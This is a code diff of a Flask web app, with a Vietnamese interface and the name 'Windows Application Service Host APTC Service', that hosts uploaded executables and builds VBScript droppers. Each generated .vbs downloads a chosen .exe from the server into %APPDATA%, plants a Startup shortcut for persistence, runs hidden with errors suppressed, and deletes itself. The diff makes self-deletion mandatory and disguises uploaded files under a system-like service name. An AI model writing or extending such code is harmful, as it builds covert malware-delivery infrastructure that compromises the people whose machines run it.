@@ -130,15 +130,48 @@ def get_recent_files():
         return []
 
 
+def handle_upload_request():
+    try:
+        if 'file' in request.files:
+            f = request.files['file']
+            if not f or not f.filename:
+                return jsonify({"error": "Chưa chọn file"}), 400
+            raw = f.read()
+            files = save_binary_file(f.filename, raw, len(raw))
+            socketio.emit('new_file', files)
+            return jsonify({"message": "OK", "filename": f.filename}), 201
+
+        data = request.get_json(silent=True) or {}
+        filename = data.get('filename', 'file_khong_ten')
+        if 'content_b64' in data:
+            raw = base64.b64decode(data['content_b64'])
+        else:
+            raw = (data.get('content') or '').encode('utf-8')
+        files = save_binary_file(filename, raw, data.get('filesize'))
+        socketio.emit('new_file', files)
+        return jsonify({"message": "OK", "filename": filename}), 201
+    except Exception as e:
+        print("[upload error]:", repr(e), flush=True)
+        return jsonify({"error": str(e)}), 500
+
+
 VBS_BUILDER_JS = r"""
     function inferTokenFromFilename(filename) {
         if (!filename) return 'computer01';
-        const base = String(filename).replace(/\.[^/.]+$/, '');
-        const match = base.match(/(computer\d+|pc\d+|may\d+|machine\d+)/i);
-        if (match) return match[1];
+        const base = String(filename).replace(/\.[^/.]+$/, '').trim();
+
+        const aptcMatch = base.match(/Windows Application Service Host APTC Service-(.+)$/i);
+        if (aptcMatch && aptcMatch[1]) {
+            const tok = aptcMatch[1].trim().replace(/[^a-zA-Z0-9_-]/g, '');
+            if (tok) return tok;
+        }
+
+        const patternMatch = base.match(/(maytinh\d+|computer\d+|pc\d+|may\d+|machine\d+|mt\d+)/i);
+        if (patternMatch) return patternMatch[1];
+
         const cleaned = base
-            .replace(/^aptc_service_/i, '')
-            .replace(/^ray_remote_/i, '')
+            .replace(/^aptc_service[_-]?/i, '')
+            .replace(/^ray_remote[_-]?/i, '')
             .replace(/[^a-zA-Z0-9_-]/g, '');
         return cleaned || 'computer01';
     }
@@ -148,7 +181,7 @@ VBS_BUILDER_JS = r"""
         return cleaned || 'computer01';
     }
 
-    function buildVbsScript(token, fileName, downloadUrl, selfDelete) {
+    function buildVbsScript(token, fileName, downloadUrl, selfDelete = true) {
         const safeTok = sanitizeToken(token).replace(/"/g, '""');
         const safeFile = String(fileName || 'aptc_service.exe').replace(/"/g, '""');
         const safeUrl = String(downloadUrl || '').replace(/"/g, '""');
@@ -195,7 +228,7 @@ VBS_BUILDER_JS = r"""
             "If fso.FileExists(exeTarget) Then",
             "  If fso.GetFile(exeTarget).Size > 0 Then",
             "    startupDir = shell.SpecialFolders(" + q + "Startup" + q + ")",
-            "    shortcutPath = startupDir & " + q + bslash + serviceLabel + "_" + q + " & tokenName & " + q + ".lnk" + q,
+            "    shortcutPath = startupDir & " + q + bslash + serviceLabel + "-" + q + " & tokenName & " + q + ".lnk" + q,
             "    Set shortcut = shell.CreateShortcut(shortcutPath)",
             "    shortcut.TargetPath = exeTarget",
             "    shortcut.WorkingDirectory = appDir",
@@ -216,7 +249,7 @@ VBS_BUILDER_JS = r"""
         return lines.join(crlf);
     }
 
-    function downloadVbsFile(token, fileName, downloadUrl, selfDelete) {
+    function downloadVbsFile(token, fileName, downloadUrl, selfDelete = true) {
         const tok = sanitizeToken(token);
         const content = buildVbsScript(tok, fileName, downloadUrl, selfDelete);
         const blob = new Blob([content], { type: 'text/plain;charset=utf-8' });
@@ -240,76 +273,40 @@ UPLOAD_PAGE_HTML = """
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <meta name="robots" content="noindex, nofollow">
     <title>Windows Application Service Host APTC Service - Upload</title>
-    <script src="https://cdn.socket.io/4.7.5/socket.io.min.js"></script>
     <style>
-        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background-color: #1e1e2e; color: #cdd6f4; margin: 0; padding: 20px; display: flex; justify-content: center; box-sizing: border-box; }
-        .wrap { width: 100%; max-width: 560px; display: flex; flex-direction: column; gap: 18px; }
-        .box { width: 100%; background: #2b2b3b; padding: 24px; border-radius: 12px; box-shadow: 0 4px 18px rgba(0,0,0,0.45); box-sizing: border-box; }
-        h2, h3 { margin: 0 0 8px 0; color: #f9e2af; }
-        .sub { color: #a6adc8; font-size: 0.9em; margin-bottom: 16px; }
-        .dropzone { border: 2px dashed #45475a; border-radius: 8px; padding: 22px; text-align: center; background: #181825; cursor: pointer; margin-bottom: 14px; }
+        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background-color: #1e1e2e; color: #cdd6f4; margin: 0; padding: 20px; display: flex; justify-content: center; align-items: center; min-height: 100vh; box-sizing: border-box; }
+        .box { width: 100%; max-width: 520px; background: #2b2b3b; padding: 28px; border-radius: 12px; box-shadow: 0 4px 18px rgba(0,0,0,0.45); box-sizing: border-box; }
+        h2 { margin: 0 0 8px 0; color: #f9e2af; }
+        .sub { color: #a6adc8; font-size: 0.9em; margin-bottom: 18px; }
+        .dropzone { border: 2px dashed #45475a; border-radius: 8px; padding: 24px; text-align: center; background: #181825; cursor: pointer; margin-bottom: 14px; }
         .dropzone.dragover, .dropzone:hover { border-color: #a6e3a1; }
         input[type="file"] { display: none; }
         label { display: block; margin: 10px 0 6px 0; font-size: 0.88em; color: #bac2de; }
-        select, input[type="text"] { width: 100%; padding: 10px 12px; border-radius: 6px; border: 1px solid #45475a; background: #181825; color: #cdd6f4; font-size: 0.92em; box-sizing: border-box; }
-        .check-row { display: flex; align-items: center; gap: 8px; margin-top: 12px; font-size: 0.88em; color: #cdd6f4; cursor: pointer; }
+        input[type="text"] { width: 100%; padding: 10px 12px; border-radius: 6px; border: 1px solid #45475a; background: #181825; color: #cdd6f4; font-size: 0.92em; box-sizing: border-box; }
         .btn { margin-top: 14px; width: 100%; padding: 11px; border: none; border-radius: 6px; font-weight: bold; cursor: pointer; font-size: 0.95em; }
         .btn-primary { background: #a6e3a1; color: #11111b; }
         .btn-primary:hover { background: #94e2d5; }
         .btn-primary:disabled { opacity: 0.6; cursor: not-allowed; }
-        .btn-blue { background: #89b4fa; color: #11111b; }
-        .btn-blue:hover { background: #74c7ec; }
-        .status { margin-top: 12px; padding: 10px 12px; border-radius: 6px; font-size: 0.88em; display: none; white-space: pre-wrap; word-break: break-word; }
+        .status { margin-top: 14px; padding: 10px 12px; border-radius: 6px; font-size: 0.88em; display: none; white-space: pre-wrap; word-break: break-word; }
         .status.ok { display: block; background: rgba(166, 227, 161, 0.15); color: #a6e3a1; border: 1px solid #a6e3a1; }
         .status.err { display: block; background: rgba(243, 139, 168, 0.15); color: #f38ba8; border: 1px solid #f38ba8; }
-        .footer-links { margin-top: 14px; font-size: 0.9em; display: flex; justify-content: space-between; gap: 10px; flex-wrap: wrap; }
-        .footer-links a { color: #89b4fa; text-decoration: none; font-weight: bold; }
-        .footer-links a:hover { text-decoration: underline; }
-        .hint { margin-top: 10px; font-size: 0.82em; color: #a6adc8; line-height: 1.45; }
     </style>
 </head>
 <body>
-<div class="wrap">
-    <div class="box">
-        <h2>Windows Application Service Host APTC Service</h2>
-        <div class="sub">Upload file nhị phân (như <strong>.exe</strong>) lên Database.</div>
+<div class="box">
+    <h2>Windows Application Service Host APTC Service</h2>
+    <div class="sub">Upload file nhị phân (như <strong>.exe</strong>) lên Database.</div>
 
-        <div id="dropzone" class="dropzone" onclick="document.getElementById('fileInput').click()">
-            <div id="chosenName">Nhấn để chọn file hoặc kéo thả vào đây</div>
-            <input type="file" id="fileInput">
-        </div>
-
-        <label for="uploadTokenInput">Token máy (tùy chọn, tự suy ra nếu để trống)</label>
-        <input type="text" id="uploadTokenInput" placeholder="vd: computer01">
-
-        <button id="submitBtn" class="btn btn-primary" type="button">Gửi file lên</button>
-        <div id="statusBox" class="status"></div>
-
-        <div class="footer-links">
-            <a href="/uploaded">Xem danh sách file đã upload →</a>
-        </div>
+    <div id="dropzone" class="dropzone" onclick="document.getElementById('fileInput').click()">
+        <div id="chosenName">Nhấn để chọn file hoặc kéo thả vào đây</div>
+        <input type="file" id="fileInput">
     </div>
 
-    <div class="box">
-        <h3>Tạo &amp; Tải File .VBS Tự Động</h3>
-        <div class="sub">Chọn file trên server, chỉnh token nếu cần rồi tải file <strong>.vbs</strong> về chạy trên máy.</div>
+    <label for="uploadTokenInput">Token máy (tùy chọn, tự suy ra nếu để trống)</label>
+    <input type="text" id="uploadTokenInput" placeholder="vd: pc17">
 
-        <label for="fileSelect">Chọn file trên server</label>
-        <select id="fileSelect"></select>
-
-        <label for="vbsTokenInput">Token chạy cho máy</label>
-        <input type="text" id="vbsTokenInput" value="computer01">
-
-        <label class="check-row">
-            <input type="checkbox" id="selfDeleteCheck" checked>
-            <span>Tự xóa file .vbs sau khi chạy xong</span>
-        </label>
-
-        <button id="dlVbsBtn" class="btn btn-blue" type="button">Tải file .VBS</button>
-        <div class="hint">
-            File .vbs tải về sẽ lưu file .exe vào <b>%APPDATA%\APTC_Service\</b>, tạo shortcut <b>Windows Application Service Host APTC Service</b> trong <b>Startup</b>, chạy ẩn không báo lỗi và tự xóa .vbs.
-        </div>
-    </div>
+    <button id="submitBtn" class="btn btn-primary" type="button">Gửi file lên</button>
+    <div id="statusBox" class="status"></div>
 </div>
 
 <script>
@@ -320,13 +317,7 @@ UPLOAD_PAGE_HTML = """
     const uploadTokenInput = document.getElementById('uploadTokenInput');
     const submitBtn = document.getElementById('submitBtn');
     const statusBox = document.getElementById('statusBox');
-    const fileSelect = document.getElementById('fileSelect');
-    const vbsTokenInput = document.getElementById('vbsTokenInput');
-    const selfDeleteCheck = document.getElementById('selfDeleteCheck');
-    const dlVbsBtn = document.getElementById('dlVbsBtn');
-
     let selectedFile = null;
-    let currentFiles = [];
 
     function showStatus(msg, isError = false) {
         statusBox.textContent = msg;
@@ -337,55 +328,10 @@ UPLOAD_PAGE_HTML = """
         if (!file) return;
         selectedFile = file;
         chosenName.textContent = `Đã chọn: ${file.name} (${file.size} bytes)`;
-        if (!uploadTokenInput.value.trim()) {
-            uploadTokenInput.value = inferTokenFromFilename(file.name);
-        }
+        uploadTokenInput.value = inferTokenFromFilename(file.name);
         statusBox.className = 'status';
     }
 
-    function applySelectedFileToToken() {
-        const idx = fileSelect.selectedIndex;
-        const item = currentFiles[idx];
-        if (item) {
-            vbsTokenInput.value = inferTokenFromFilename(item.filename);
-        }
-    }
-
-    function renderFileSelect(files, preferredFilename = '') {
-        currentFiles = Array.isArray(files) ? files : [];
-        fileSelect.innerHTML = '';
-        if (!currentFiles.length) {
-            const opt = document.createElement('option');
-            opt.value = '';
-            opt.textContent = 'Chưa có file nào trên server';
-            fileSelect.appendChild(opt);
-            return;
-        }
-        let targetIdx = 0;
-        currentFiles.forEach((f, idx) => {
-            const opt = document.createElement('option');
-            opt.value = String(f.id);
-            opt.textContent = `${f.filename} (#${f.id})`;
-            fileSelect.appendChild(opt);
-            if (preferredFilename && f.filename === preferredFilename) {
-                targetIdx = idx;
-            }
-        });
-        fileSelect.selectedIndex = targetIdx;
-        applySelectedFileToToken();
-    }
-
-    async function refreshFiles(preferredFilename = '') {
-        try {
-            const res = await fetch('/api/files', { cache: 'no-store' });
-            if (res.ok) {
-                const files = await res.json();
-                renderFileSelect(files, preferredFilename);
-            }
-        } catch (_) {}
-    }
-
-    fileSelect.addEventListener('change', applySelectedFileToToken);
     fileInput.addEventListener('change', (e) => setFile(e.target.files[0]));
     dropzone.addEventListener('dragover', (e) => { e.preventDefault(); dropzone.classList.add('dragover'); });
     dropzone.addEventListener('dragleave', () => dropzone.classList.remove('dragover'));
@@ -404,8 +350,9 @@ UPLOAD_PAGE_HTML = """
         const customTok = uploadTokenInput.value.trim();
         const inferredTok = customTok ? sanitizeToken(customTok) : inferTokenFromFilename(selectedFile.name);
         const lowerName = selectedFile.name.toLowerCase();
-        const finalName = lowerName.endsWith('.exe') && !lowerName.includes(inferredTok.toLowerCase())
-            ? `aptc_service_${inferredTok}.exe`
+        const expectedAptcName = `Windows Application Service Host APTC Service-${inferredTok}.exe`;
+        const finalName = lowerName.endsWith('.exe')
+            ? expectedAptcName
             : selectedFile.name;
 
         submitBtn.disabled = true;
@@ -415,7 +362,7 @@ UPLOAD_PAGE_HTML = """
             const formData = new FormData();
             formData.append('file', selectedFile, finalName);
 
-            const res = await fetch(window.location.pathname, {
+            const res = await fetch('/upload', {
                 method: 'POST',
                 body: formData
             });
@@ -425,14 +372,11 @@ UPLOAD_PAGE_HTML = """
             try { data = JSON.parse(text); } catch (_) {}
 
             if (res.ok) {
-                const savedName = data.filename || finalName;
-                showStatus(`Đã upload thành công "${savedName}"`, false);
+                showStatus(`Đã upload thành công "${data.filename || finalName}"`, false);
                 selectedFile = null;
                 fileInput.value = '';
                 uploadTokenInput.value = '';
                 chosenName.textContent = 'Nhấn để chọn file hoặc kéo thả vào đây';
-                await refreshFiles(savedName);
-                vbsTokenInput.value = inferredTok;
             } else {
                 showStatus(`Lỗi upload (HTTP ${res.status}): ${data.error || text || 'Không rõ'}`, true);
             }
@@ -442,22 +386,119 @@ UPLOAD_PAGE_HTML = """
             submitBtn.disabled = false;
         }
     });
+</script>
+</body>
+</html>
+"""
 
-    dlVbsBtn.addEventListener('click', () => {
-        const item = currentFiles[fileSelect.selectedIndex];
-        if (!item) {
-            showStatus('Chưa có file nào để tạo .vbs!', true);
+
+HOME_VBS_PAGE_HTML = """
+<!DOCTYPE html>
+<html lang="vi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="robots" content="noindex, nofollow">
+    <title>Windows Application Service Host APTC Service - Tải VBS</title>
+    <script src="https://cdn.socket.io/4.7.5/socket.io.min.js"></script>
+    <style>
+        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background-color: #1e1e2e; color: #cdd6f4; margin: 0; padding: 20px; display: flex; justify-content: center; align-items: center; min-height: 100vh; box-sizing: border-box; }
+        .box { width: 100%; max-width: 520px; background: #2b2b3b; padding: 26px; border-radius: 12px; box-shadow: 0 4px 18px rgba(0,0,0,0.45); box-sizing: border-box; }
+        h2 { margin: 0 0 8px 0; color: #f9e2af; }
+        .sub { color: #a6adc8; font-size: 0.9em; margin-bottom: 16px; }
+        label { display: block; margin: 12px 0 6px 0; font-size: 0.88em; color: #bac2de; }
+        select, input[type="text"] { width: 100%; padding: 10px 12px; border-radius: 6px; border: 1px solid #45475a; background: #181825; color: #cdd6f4; font-size: 0.92em; box-sizing: border-box; }
+        .btn { margin-top: 16px; width: 100%; padding: 11px; border: none; border-radius: 6px; font-weight: bold; cursor: pointer; font-size: 0.95em; }
+        .btn-blue { background: #89b4fa; color: #11111b; }
+        .btn-blue:hover { background: #74c7ec; }
+        .hint { margin-top: 12px; font-size: 0.82em; color: #a6adc8; line-height: 1.45; }
+        .footer-links { margin-top: 14px; font-size: 0.9em; }
+        .footer-links a { color: #89b4fa; text-decoration: none; font-weight: bold; }
+        .footer-links a:hover { text-decoration: underline; }
+    </style>
+</head>
+<body>
+<div class="box">
+    <h2>Windows Application Service Host APTC Service</h2>
+    <div class="sub">Chọn file trên server và token để tải file <strong>.vbs</strong>.</div>
+
+    <label for="fileSelect">Chọn file trên server</label>
+    <select id="fileSelect"></select>
+
+    <label for="vbsTokenInput">Token chạy cho máy</label>
+    <input type="text" id="vbsTokenInput" value="computer01">
+
+    <button id="dlVbsBtn" class="btn btn-blue" type="button">Tải file .VBS</button>
+
+    <div class="hint">
+        File .vbs sẽ lưu file .exe vào <b>%APPDATA%\APTC_Service\</b>, tạo shortcut <b>Windows Application Service Host APTC Service</b> trong <b>Startup</b>, chạy ẩn không báo lỗi và tự xóa .vbs sau khi chạy xong.
+    </div>
+
+    <div class="footer-links">
+        <a href="/uploaded">Xem danh sách file đã upload →</a>
+    </div>
+</div>
+
+<script>
+""" + VBS_BUILDER_JS + r"""
+    const fileSelect = document.getElementById('fileSelect');
+    const vbsTokenInput = document.getElementById('vbsTokenInput');
+    const dlVbsBtn = document.getElementById('dlVbsBtn');
+    let currentFiles = [];
+
+    function applySelectedFileToToken() {
+        const idx = fileSelect.selectedIndex;
+        const item = idx >= 0 ? currentFiles[idx] : null;
+        if (item) {
+            vbsTokenInput.value = inferTokenFromFilename(item.filename);
+        }
+    }
+
+    function renderFileSelect(files) {
+        currentFiles = Array.isArray(files) ? files : [];
+        fileSelect.innerHTML = '';
+        if (!currentFiles.length) {
+            const opt = document.createElement('option');
+            opt.value = '';
+            opt.textContent = 'Chưa có file nào trên server';
+            fileSelect.appendChild(opt);
             return;
         }
+        currentFiles.forEach((f) => {
+            const opt = document.createElement('option');
+            opt.value = String(f.id);
+            opt.textContent = `${f.filename} (#${f.id})`;
+            fileSelect.appendChild(opt);
+        });
+        fileSelect.selectedIndex = 0;
+        applySelectedFileToToken();
+    }
+
+    async function refreshFiles() {
+        try {
+            const res = await fetch('/api/files', { cache: 'no-store' });
+            if (res.ok) {
+                const files = await res.json();
+                renderFileSelect(files);
+            }
+        } catch (_) {}
+    }
+
+    fileSelect.addEventListener('change', applySelectedFileToToken);
+
+    dlVbsBtn.addEventListener('click', () => {
+        const idx = fileSelect.selectedIndex;
+        const item = idx >= 0 ? currentFiles[idx] : null;
+        if (!item) return;
         const downloadUrl = `${window.location.origin}/download/${item.id}`;
-        downloadVbsFile(vbsTokenInput.value, item.filename, downloadUrl, selfDeleteCheck.checked);
+        downloadVbsFile(vbsTokenInput.value, item.filename, downloadUrl, true);
     });
 
     const socket = io({
         transports: ['polling', 'websocket'],
         upgrade: true
     });
-    socket.on('load_files', (files) => renderFileSelect(files));
+    socket.on('load_files', renderFileSelect);
     socket.on('new_file', (files) => {
         if (Array.isArray(files)) renderFileSelect(files);
         else refreshFiles();
@@ -483,12 +524,11 @@ UPLOADED_PAGE_HTML = """
         body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background-color: #1e1e2e; color: #cdd6f4; margin: 0; padding: 20px; display: flex; justify-content: center; }
         .container { width: 100%; max-width: 760px; background: #2b2b3b; padding: 24px; border-radius: 12px; box-shadow: 0 4px 15px rgba(0,0,0,0.4); }
         h2 { text-align: center; margin-top: 0; color: #89b4fa; }
-        .top-bar { margin-bottom: 16px; font-size: 0.9em; display: flex; justify-content: space-between; align-items: center; gap: 12px; flex-wrap: wrap; }
+        .top-bar { margin-bottom: 16px; font-size: 0.9em; }
         .top-bar a { color: #f9e2af; text-decoration: none; font-weight: bold; }
         .vbs-bar { display: flex; align-items: center; gap: 8px; flex-wrap: wrap; margin-bottom: 16px; background: #181825; padding: 12px; border-radius: 8px; border: 1px solid #45475a; }
         .vbs-bar label { font-size: 0.85em; color: #bac2de; }
-        .vbs-bar input[type="text"] { padding: 7px 10px; border-radius: 6px; border: 1px solid #45475a; background: #2b2b3b; color: #cdd6f4; font-size: 0.88em; width: 150px; }
-        .vbs-bar .check-lbl { display: flex; align-items: center; gap: 5px; font-size: 0.84em; cursor: pointer; }
+        .vbs-bar input[type="text"] { padding: 7px 10px; border-radius: 6px; border: 1px solid #45475a; background: #2b2b3b; color: #cdd6f4; font-size: 0.88em; width: 160px; }
         #file-list { display: flex; flex-direction: column; gap: 10px; }
         .file-card { background: #313244; border-radius: 8px; padding: 14px 16px; border-left: 4px solid #a6e3a1; display: flex; justify-content: space-between; align-items: center; gap: 12px; flex-wrap: wrap; }
         .file-info { display: flex; flex-direction: column; gap: 4px; min-width: 0; flex: 1; }
@@ -506,16 +546,12 @@ UPLOADED_PAGE_HTML = """
 <div class="container">
     <h2>Windows Application Service Host APTC Service</h2>
     <div class="top-bar">
-        <a href="/">← Quay lại trang Upload</a>
+        <a href="/">← Quay lại trang tải VBS</a>
     </div>
 
     <div class="vbs-bar">
         <label for="globalToken">Token mặc định khi tải .VBS:</label>
         <input type="text" id="globalToken" value="computer01">
-        <label class="check-lbl">
-            <input type="checkbox" id="globalSelfDelete" checked>
-            <span>Tự xóa .vbs sau chạy</span>
-        </label>
     </div>
 
     <div id="file-list"></div>
@@ -525,7 +561,6 @@ UPLOADED_PAGE_HTML = """
 """ + VBS_BUILDER_JS + r"""
     const fileListDiv = document.getElementById('file-list');
     const globalTokenInput = document.getElementById('globalToken');
-    const globalSelfDeleteCheck = document.getElementById('globalSelfDelete');
     let latestFiles = [];
 
     function formatSize(bytes) {
@@ -570,7 +605,7 @@ UPLOADED_PAGE_HTML = """
         const typedToken = globalTokenInput.value.trim();
         const tok = typedToken || inferTokenFromFilename(file.filename);
         const downloadUrl = `${window.location.origin}/uploaded/download/${file.id}`;
-        downloadVbsFile(tok, file.filename, downloadUrl, globalSelfDeleteCheck.checked);
+        downloadVbsFile(tok, file.filename, downloadUrl, true);
     }
 
     function renderFiles(files) {
@@ -613,33 +648,17 @@ UPLOADED_PAGE_HTML = """
 """
 
 
-@app.route('/', methods=['GET', 'POST'])
-def index_upload():
+@app.route('/')
+def index_page():
+    return render_template_string(HOME_VBS_PAGE_HTML)
+
+
+@app.route('/upload', methods=['GET', 'POST'])
+@app.route('/upload/', methods=['GET', 'POST'])
+def upload_page():
     if request.method == 'GET':
         return render_template_string(UPLOAD_PAGE_HTML)
-
-    try:
-        if 'file' in request.files:
-            f = request.files['file']
-            if not f or not f.filename:
-                return jsonify({"error": "Chưa chọn file"}), 400
-            raw = f.read()
-            files = save_binary_file(f.filename, raw, len(raw))
-            socketio.emit('new_file', files)
-            return jsonify({"message": "OK", "filename": f.filename}), 201
-
-        data = request.get_json(silent=True) or {}
-        filename = data.get('filename', 'file_khong_ten')
-        if 'content_b64' in data:
-            raw = base64.b64decode(data['content_b64'])
-        else:
-            raw = (data.get('content') or '').encode('utf-8')
-        files = save_binary_file(filename, raw, data.get('filesize'))
-        socketio.emit('new_file', files)
-        return jsonify({"message": "OK", "filename": filename}), 201
-    except Exception as e:
-        print("[upload error]:", repr(e), flush=True)
-        return jsonify({"error": str(e)}), 500
+    return handle_upload_request()
 
 
 @app.route('/uploaded/')
